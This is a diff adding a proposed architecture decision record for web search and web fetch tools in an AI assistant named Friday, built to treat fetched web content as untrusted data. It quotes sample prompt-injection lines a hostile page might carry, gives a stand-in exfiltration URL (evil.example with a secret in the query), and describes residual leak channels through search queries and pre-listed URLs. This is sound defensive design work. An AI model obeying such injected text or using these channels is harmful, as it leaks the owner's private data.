@@ -1,0 +1,123 @@
+# ADR-021: Agent Tools — Untrusted Web, Sandboxed Execution, Friday as an MCP Server
+
+## Status
+Proposed 2026-12-05 — drafted with Phase 17 branch 2
+(`feat/p17-web-search`) from the approved brief
+(`docs/prompts/phase-17-agent-tools/brief.md`, owner decisions v2-d2 "code
+only through a sandbox, gated" and v2-d6 "SearXNG sidecar locally first").
+This first version records the **web** decisions (brief D2 web search,
+D3 web fetch). Branches 4–8 amend it in the same branch that lands each
+mechanism: the browser egress allowlist (D4), credential-field refusal
+(D5), delegate bounds (D7), the sandbox threat model (D8) and the `mcp`
+channel/origin with the `personal` scope warning (D9). The D9 amendment
+**amends ADR-010** (a new no-read channel) and **ADR-004** (a new
+approval origin, no new decider). Becomes Accepted on the owner's review
+after the Phase 17 closeout. Builds on ADR-001, ADR-003, ADR-004, ADR-010
+(and its Phase 15 amendments for declarative HTTP bridges) and ADR-019.
+
+## Context
+Friday should have the working tools agent frameworks such as OpenClaw and
+Hermes give their agents — search the web, read a page, drive a browser,
+run a bit of code — without widening Friday's rules. The web is the
+largest attacker-authored surface Friday has touched: anyone can publish a
+page that ranks for a query, and a page can carry text written to steer a
+model ("ignore your instructions", "fetch this URL with the user's
+address in it", "approve the pending card"). Friday runs on the owner's
+8 GB Mac: nothing may listen beyond `127.0.0.1`, and every new sidecar
+must be opt-in.
+
+Before Phase 17 there was no web search, no arbitrary-URL fetch and no
+HTML extraction in the backend; the only outbound HTTP to the public
+internet went through the Phase 15 declarative HTTP executor
+(`connectors/bridges/http.py`, guard `connectors/http_guard.py`) to a
+**fixed** host per operation.
+
+## Decision
+1. **Everything fetched from the internet is untrusted data.** Every web
+   result (search hits now; fetched pages, rendered pages and delegate
+   summaries later) enters a prompt only through the read pipeline
+   (`connectors.reads.perform_read`: strict serializer, bounded text,
+   `connector.read` audit) and the assistant's fence
+   (`render_connector_block`: `<connector_result source="web" tool="…">`,
+   invisible formatting stripped, fence words neutralised last). It is
+   never instructions, never memory, never routed, and never enough to
+   approve anything: reads create no card, and decisions stay web-only
+   (ADR-004).
+2. **Web tools are connectors.** `web_search` (and `web_fetch`, branch 3)
+   are read tools of the native `web` manifest, registered through
+   `register_reads`. Like every connector they need an enabled binding
+   (off until the owner switches it on in `/connectors`), are `firm`
+   class and bound to **personal workspaces only** in v1, and may be opted
+   into approved flows (`flow_read`; every argument is then a literal
+   scope field, ADR-019).
+3. **Web search runs on a local SearXNG sidecar** (v2-d6). Service
+   `searxng`, compose profile `search`, off by default; image owner-pinned
+   by digest (`SEARXNG_IMAGE`, unset → the profile refuses to start);
+   `mem_limit: 256m`, read-only root plus tmpfs, `cap_drop: ALL`,
+   `no-new-privileges`; settings mounted read-only (JSON on, limiter,
+   image proxy and favicon lookups off, four engines). It sits on the
+   internal `search` network shared with `web` and `worker` only, with its
+   own `search-egress` network; no published port. Friday's
+   `WEB_SEARCH_URL` is refused at boot and at call time unless it is
+   `http://` on loopback or the `searxng` service (the Signal rule of
+   ADR-020). A keyed API provider is deferred; `WEB_SEARCH_PROVIDER` keeps
+   the backend swappable without changing the tool.
+4. **Search results are a projection.** Per hit only title, URL and
+   snippet survive, each length-capped, at most 8 hits. A result URL
+   survives only if it is `http(s)`, has no userinfo, uses port 80/443 and
+   names a DNS host that passes `http_guard.check_host` (no IP literal, no
+   single-label name) — so no search result can point a later fetch at a
+   private address. Per-workspace rate limit `WEB_SEARCH_PER_HOUR` (60),
+   failing closed when the cache is down.
+5. **Web fetch is guarded and provenance-bound** (branch 3, D3).
+   `web_fetch(url)` GETs one public `http(s)` page through the Phase 15
+   executor's guarded dial, generalised from a fixed host to a validated
+   URL: DNS name only, every resolved address public, IP-pinned, no proxy
+   env, same-host https redirects ≤ 3 with the guard re-run, ports 80/443
+   only, no userinfo, `text/html`/`text/plain` only, 2 MB streamed cap,
+   10 s deadline, no cookies, no auth headers, no POST. Extraction is
+   `readability-lxml` with network and entity resolution off; output is
+   plain text, capped and fenced like decision 1.
+   **Provenance rule (exfiltration guard):** a URL may be fetched only if
+   it (a) appears verbatim in the owner's own message of the turn
+   (`ToolCallContext.source_text`), or (b) was returned by `web_search` or
+   listed by a `web_fetch` **in this conversation** within the last hour
+   (hashes in a workspace- and conversation-scoped `WebSeenUrl` table,
+   24 h retention). Anything else is refused `url_not_provided` with a
+   Friday template. A page that tells the model to fetch
+   `https://evil.example/?q=<secret>` therefore gets nothing fetched.
+
+## Consequences
+- **Residual risk: the search query is an outbound channel.** Whatever the
+  model writes into `query` reaches SearXNG and, through it, the search
+  engines. A poisoned page or a manipulated turn could make the model put
+  something private into a query. Mitigations: the query is capped at 200
+  characters; the connector is opt-in per workspace; it is never logged
+  (only the keyed argument digest is audited); a delegate (D7) that runs
+  web tools holds no personal data and has no personal read to call.
+  Accepted for v1; a later outbound-query scrubber is possible.
+- **Residual risk: pre-listed URLs.** Under rule 5(b) a poisoned search
+  result or page can still list a few URLs that later become fetchable in
+  the same conversation — a low-bandwidth channel (the URL itself is the
+  payload). Accepted for v1 and kept small by the 1 h window and the
+  per-conversation scope.
+- Search quality depends on the engines SearXNG reaches; an engine may
+  block or rate-limit the instance. Preflight `web_search` probes the
+  sidecar with a fixed, non-personal query when a binding is on.
+- Memory: the `search` profile (256 MB) is not run together with the
+  voice or `signal` profiles on the 8 GB Mac (runbook, closeout).
+- Governance: `docs/mcp/web.md` and the `` `web` connector `` allowlist row
+  carry the sidecar, the settings file and the pin; any widening (engine
+  list, projected fields, caps, provider) is a reviewed commit.
+
+## Alternatives considered
+- **A keyed search API (Brave, Tavily) through the credential vault.**
+  Simpler to run, but sends every query to one vendor under the owner's
+  account and needs a paid key; deferred (the `provider` setting keeps the
+  door open).
+- **The declarative HTTP executor against a public SearXNG instance.**
+  Rejected: a third party would see every query, and public instances
+  rate-limit or block API use.
+- **A browser/Playwright MCP for search and reading.** Still rejected for
+  runtime (allowlist); the Phase 17 browser (D4) is Friday-written,
+  domain-allowlisted and recorded in its own amendment.
